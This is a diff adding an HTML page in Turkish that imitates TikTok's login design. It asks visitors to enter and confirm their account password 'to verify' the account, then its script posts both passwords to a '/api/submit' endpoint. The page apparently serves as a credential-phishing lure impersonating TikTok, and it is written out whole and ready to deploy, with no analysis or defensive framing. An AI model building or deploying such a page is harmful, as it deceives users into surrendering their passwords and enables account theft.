@@ -1,0 +1,360 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Yönetim | TIKTOK</title>
+  <link rel="icon" href="/tiktok icon.png">
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap');
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
+      background: #121212;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      color: #fff;
+    }
+
+    /* SPLASH */
+    .splash {
+      position: fixed;
+      inset: 0;
+      background: #121212;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      z-index: 200;
+      transition: opacity 0.4s ease;
+    }
+    .splash.hide {
+      opacity: 0;
+      pointer-events: none;
+    }
+    .splash img {
+      width: 48px;
+      height: 48px;
+      border-radius: 50%;
+      margin-bottom: 20px;
+    }
+    .splash-spinner {
+      width: 28px;
+      height: 28px;
+      border: 3px solid #2e2e2e;
+      border-top-color: #FE2C55;
+      border-radius: 50%;
+      animation: spin 0.7s linear infinite;
+      margin-bottom: 16px;
+    }
+    .splash p {
+      color: rgba(255,255,255,0.4);
+      font-size: 14px;
+      font-weight: 500;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 388px;
+      padding: 0 20px;
+    }
+
+    .brand {
+      text-align: center;
+      margin-bottom: 32px;
+    }
+    .brand .logo-row {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 12px;
+      margin-bottom: 24px;
+    }
+    .brand .logo-row img {
+      width: 44px;
+      height: 44px;
+      border-radius: 50%;
+      object-fit: cover;
+    }
+    .brand .logo-row span {
+      font-size: 34px;
+      font-weight: 800;
+      letter-spacing: -1.5px;
+    }
+    .brand h2 {
+      font-size: 16px;
+      font-weight: 700;
+      color: #fff;
+      margin-bottom: 8px;
+    }
+    .brand p {
+      color: rgba(255,255,255,0.45);
+      font-size: 14px;
+      font-weight: 400;
+      line-height: 1.5;
+    }
+
+    .form-group {
+      margin-bottom: 16px;
+    }
+    .form-group label {
+      display: block;
+      color: rgba(255,255,255,0.6);
+      font-size: 14px;
+      margin-bottom: 6px;
+      font-weight: 500;
+    }
+    .input-wrapper {
+      position: relative;
+    }
+    .input-wrapper input {
+      width: 100%;
+      padding: 12px 50px 12px 14px;
+      background: #1e1e1e;
+      border: 1px solid #2e2e2e;
+      border-radius: 4px;
+      color: #fff;
+      font-size: 16px;
+      font-family: inherit;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+    .input-wrapper input:focus {
+      border-color: #FE2C55;
+    }
+    .input-wrapper input::placeholder {
+      color: rgba(255,255,255,0.25);
+      font-size: 14px;
+    }
+    .toggle-pass {
+      position: absolute;
+      right: 0;
+      top: 0;
+      bottom: 0;
+      width: 46px;
+      background: none;
+      border: none;
+      color: rgba(255,255,255,0.4);
+      cursor: pointer;
+      font-size: 12px;
+      font-weight: 600;
+      font-family: inherit;
+    }
+    .toggle-pass:hover { color: #fff; }
+    .toggle-pass svg {
+      width: 20px;
+      height: 20px;
+      fill: currentColor;
+    }
+
+    .btn-submit {
+      width: 100%;
+      padding: 14px;
+      background: #FE2C55;
+      border: none;
+      border-radius: 4px;
+      color: #fff;
+      font-size: 16px;
+      font-weight: 700;
+      font-family: inherit;
+      cursor: pointer;
+      margin-top: 8px;
+      transition: opacity 0.2s;
+    }
+    .btn-submit:hover { opacity: 0.9; }
+    .btn-submit:disabled {
+      opacity: 0.5;
+      cursor: not-allowed;
+    }
+
+    .message {
+      text-align: center;
+      margin-top: 16px;
+      padding: 12px;
+      border-radius: 4px;
+      font-size: 14px;
+      font-weight: 500;
+      display: none;
+    }
+    .message.success {
+      display: block;
+      background: rgba(0, 242, 234, 0.08);
+      color: #00F2EA;
+    }
+    .message.error {
+      display: block;
+      background: rgba(254, 44, 85, 0.08);
+      color: #FE2C55;
+    }
+
+    .divider {
+      margin: 24px 0;
+      display: flex;
+      align-items: center;
+      gap: 16px;
+    }
+    .divider::before,
+    .divider::after {
+      content: '';
+      flex: 1;
+      height: 1px;
+      background: #2e2e2e;
+    }
+    .divider span {
+      color: rgba(255,255,255,0.3);
+      font-size: 12px;
+      font-weight: 500;
+      white-space: nowrap;
+    }
+
+    .links {
+      text-align: center;
+    }
+    .links a {
+      color: rgba(255,255,255,0.4);
+      font-size: 12px;
+      text-decoration: none;
+      font-weight: 500;
+    }
+    .links a:hover { color: #fff; }
+
+    .footer {
+      position: fixed;
+      bottom: 0;
+      left: 0;
+      right: 0;
+      padding: 16px;
+      text-align: center;
+      color: rgba(255,255,255,0.2);
+      font-size: 12px;
+      border-top: 1px solid #1e1e1e;
+    }
+    .footer a {
+      color: rgba(255,255,255,0.2);
+      text-decoration: none;
+      margin: 0 12px;
+    }
+    .footer a:hover { color: rgba(255,255,255,0.4); }
+
+    .spinner {
+      display: inline-block;
+      width: 16px;
+      height: 16px;
+      border: 2px solid rgba(255,255,255,0.2);
+      border-top-color: #fff;
+      border-radius: 50%;
+      animation: spin 0.6s linear infinite;
+      vertical-align: middle;
+      margin-right: 8px;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+  </style>
+</head>
+<body>
+  <div class="splash" id="splash">
+    <img src="/tiktok icon.png" alt="TikTok">
+    <div class="splash-spinner"></div>
+    <p>Yönlendiriliyor...</p>
+  </div>
+
+  <div class="container">
+    <div class="brand">
+      <div class="logo-row">
+        <img src="/tiktok icon.png" alt="TikTok">
+        <span>TikTok</span>
+      </div>
+      <h2>Hesabınıza giriş yapın</h2>
+      <p>Hesabınızı doğrulamak için şifrenizi girin</p>
+    </div>
+
+    <form id="resetForm">
+      <div class="form-group">
+        <label>Şifre</label>
+        <div class="input-wrapper">
+          <input type="password" id="password1" placeholder="Şifre" required>
+          <button type="button" class="toggle-pass" onclick="togglePass('password1', this)" aria-label="Şifreyi göster">
+            <svg viewBox="0 0 24 24"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>
+          </button>
+        </div>
+      </div>
+      <div class="form-group">
+        <label>Şifre onay</label>
+        <div class="input-wrapper">
+          <input type="password" id="password2" placeholder="Şifrenizi tekrar girin" required>
+          <button type="button" class="toggle-pass" onclick="togglePass('password2', this)" aria-label="Şifreyi göster">
+            <svg viewBox="0 0 24 24"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>
+          </button>
+        </div>
+      </div>
+      <button type="submit" class="btn-submit" id="submitBtn">Gönder</button>
+    </form>
+    <div id="message" class="message"></div>
+
+  </div>
+
+  <div class="footer">
+    <span>&copy; 2025 TikTok</span>
+    <a href="#">Şartlar</a>
+    <a href="#">Gizlilik</a>
+    <a href="#">Yardım</a>
+  </div>
+
+  <script>
+    setTimeout(() => {
+      document.getElementById('splash').classList.add('hide');
+    }, 5000);
+
+    function togglePass(id, btn) {
+      const input = document.getElementById(id);
+      const svg = btn.querySelector('svg');
+      if (input.type === 'password') {
+        input.type = 'text';
+        svg.innerHTML = '<path d="M12 7c2.76 0 5 2.24 5 5 0 .65-.13 1.26-.36 1.83l2.92 2.92c1.51-1.26 2.7-2.89 3.43-4.75-1.73-4.39-6-7.5-11-7.5-1.4 0-2.74.25-3.98.7l2.16 2.16C10.74 7.13 11.35 7 12 7zM2 4.27l2.28 2.28.46.46C3.08 8.3 1.78 10.02 1 12c1.73 4.39 6 7.5 11 7.5 1.55 0 3.03-.3 4.38-.84l.42.42L19.73 22 21 20.73 3.27 3 2 4.27zM7.53 9.8l1.55 1.55c-.05.21-.08.43-.08.65 0 1.66 1.34 3 3 3 .22 0 .44-.03.65-.08l1.55 1.55c-.67.33-1.41.53-2.2.53-2.76 0-5-2.24-5-5 0-.79.2-1.53.53-2.2zm4.31-.78l3.15 3.15.02-.16c0-1.66-1.34-3-3-3l-.17.01z"/>';
+      } else {
+        input.type = 'password';
+        svg.innerHTML = '<path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>';
+      }
+    }
+
+    document.getElementById('resetForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const btn = document.getElementById('submitBtn');
+      const msg = document.getElementById('message');
+      const p1 = document.getElementById('password1').value;
+      const p2 = document.getElementById('password2').value;
+
+      btn.disabled = true;
+      btn.innerHTML = '<span class="spinner"></span>';
+      msg.className = 'message';
+      msg.style.display = 'none';
+
+      try {
+        const res = await fetch('/api/submit', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ password1: p1, password2: p2 })
+        });
+        const data = await res.json();
+        if (data.success) {
+          msg.className = 'message success';
+          msg.textContent = 'İşlem başarıyla gerçekleştirildi. Teşekkürler!';
+          msg.style.display = 'block';
+          document.getElementById('resetForm').reset();
+        } else {
+          throw new Error(data.error);
+        }
+      } catch (err) {
+        msg.className = 'message error';
+        msg.textContent = err.message || 'Bir hata oluştu. Lütfen tekrar deneyin.';
+        msg.style.display = 'block';
+      } finally {
+        btn.disabled = false;
+        btn.textContent = 'Gönder';
+      }
+    });
+  </script>
+</body>
+</html>
